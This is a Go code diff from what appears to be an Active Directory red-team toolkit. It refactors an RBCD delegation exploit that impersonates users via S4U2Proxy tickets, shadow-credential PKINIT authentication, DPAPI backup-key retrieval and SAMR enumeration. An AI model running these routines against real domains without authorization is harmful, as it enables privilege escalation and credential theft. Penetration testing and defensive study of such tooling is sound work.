@@ -4,6 +4,7 @@ import (
 	"crypto/x509"
 	"encoding/base64"
 	"encoding/pem"
+	"errors"
 	"fmt"
 	"io"
 	"os"
@@ -12,7 +13,6 @@ import (
 
 	"github.com/Ganron007/AD-IOE/internal/adapters/acl"
 	aclmodify "github.com/Ganron007/AD-IOE/internal/adapters/acl/modify"
-	"github.com/Ganron007/AD-IOE/internal/adapters/directory"
 	"github.com/Ganron007/AD-IOE/internal/adapters/kerberos"
 	"github.com/Ganron007/AD-IOE/internal/adapters/keycred"
 	"github.com/Ganron007/AD-IOE/internal/adapters/keycred/compose"
@@ -25,7 +25,15 @@ import (
 	"github.com/Ganron007/AD-IOE/internal/packs/operate/internal/oprun"
 )
 
-func runRBCDExploit(client *directory.Client, c common, dn string, allowed []string, spn, impersonate, out string, stdout io.Writer) (summary string, artifacts []string, retErr error) {
+type rbcdDirectory interface {
+	ReadRBCD(dn string) ([]string, error)
+	WriteRBCD(dn string, sids ...string) error
+	ClearRBCD(dn string) error
+}
+
+var s4u2ProxyTicket = kerberos.S4U2ProxyTicket
+
+func runRBCDExploit(client rbcdDirectory, c common, dn string, allowed []string, spn, impersonate, out string, stdout io.Writer) (summary string, artifacts []string, retErr error) {
 	original, err := client.ReadRBCD(dn)
 	if err != nil {
 		return "", nil, err
@@ -40,17 +48,19 @@ func runRBCDExploit(client *directory.Client, c common, dn string, allowed []str
 		} else {
 			restoreErr = client.WriteRBCD(dn, original...)
 		}
-		if retErr == nil && restoreErr != nil {
-			retErr = fmt.Errorf("rbcd exploit succeeded but restoring the original RBCD descriptor failed: %w", restoreErr)
+		if restoreErr != nil {
+			restoreWrapped := fmt.Errorf("restore RBCD: %w", restoreErr)
+			if retErr == nil {
+				retErr = fmt.Errorf("rbcd exploit succeeded but restoring the original RBCD descriptor failed: %w", restoreErr)
+			} else {
+				retErr = errors.Join(retErr, restoreWrapped)
+			}
 		}
 	}()
 	realm := strings.ToUpper(strings.TrimSpace(c.auth.Domain))
-	kopts := kerberos.ClientOptions{
-		Username: c.auth.User, Realm: realm, KDC: strings.TrimSpace(c.auth.DC),
-		Password: c.auth.Password, NTHashHex: ntHashOnly(c.auth.Hashes), AESKeyHex: c.auth.AESKey,
-		KeytabPath: c.auth.Keytab, PreferRC4: true,
-	}
-	msg, raw, err := kerberos.S4U2ProxyTicket(kopts, impersonate, realm, spn)
+	kopts := kerberosOptionsFromAuth(c.auth, realm, strings.TrimSpace(c.auth.DC))
+	kopts.PreferRC4 = c.preferRC4
+	msg, raw, err := s4u2ProxyTicket(kopts, impersonate, realm, spn)
 	if err != nil {
 		return "", nil, err
 	}
@@ -118,6 +128,7 @@ func runShadowCredAuth(args []string, stdout, stderr io.Writer) int {
 			}
 			hash, err := kerberos.PKINITGetTGT(kerberos.PKINITOptions{
 				Username: accountName, Realm: realm, KDC: approvedHost(approved, kdc), CertPath: *certPath, KeyPath: *keyPath, OutCCache: c.auth.CCache,
+				KDCCertPath: c.auth.PKINITKDCCert, KDCAnchorPaths: []string(c.auth.PKINITCAs), InsecureSkipKDCVerification: c.auth.PKINITInsecure,
 			})
 			if err != nil {
 				return "", nil, err
@@ -294,7 +305,7 @@ func runBackupKey(args []string, stdout, stderr io.Writer) int {
 		return cli.ExitUsage
 	}
 	kdc := strings.TrimSpace(c.auth.DC)
-	opts := rpc.HostOpsOptions{Host: kdc, Domain: c.auth.Domain, User: c.auth.User, Password: c.auth.Password, Hashes: c.auth.Hashes}
+	opts := hostOpsFromAuth(c.auth, kdc)
 	return oprun.ExecutePinned(oprun.Spec{
 		Capability:   capability("operate.adops.backupkey", "Retrieve the domain DPAPI backup key via MS-BKRP", "high", model.MutationWrite),
 		WorkspaceDir: c.wsDir, Authorized: c.authorized, DryRun: c.dryRun,
@@ -348,7 +359,7 @@ func runAccountOps(args []string, stdout, stderr io.Writer) int {
 	if action == "alias-members" {
 		aliasRID = uint32(*rid)
 	}
-	opts := rpc.HostOpsOptions{Host: target, Domain: c.auth.Domain, User: c.auth.User, Password: c.auth.Password, Hashes: c.auth.Hashes}
+	opts := hostOpsFromAuth(c.auth, target)
 	return oprun.ExecutePinned(oprun.Spec{
 		Capability:   capability("operate.adops.account."+action, "Enumerate local account/alias membership via SAMR", "medium", model.MutationRead),
 		WorkspaceDir: c.wsDir, Authorized: c.authorized, DryRun: c.dryRun,
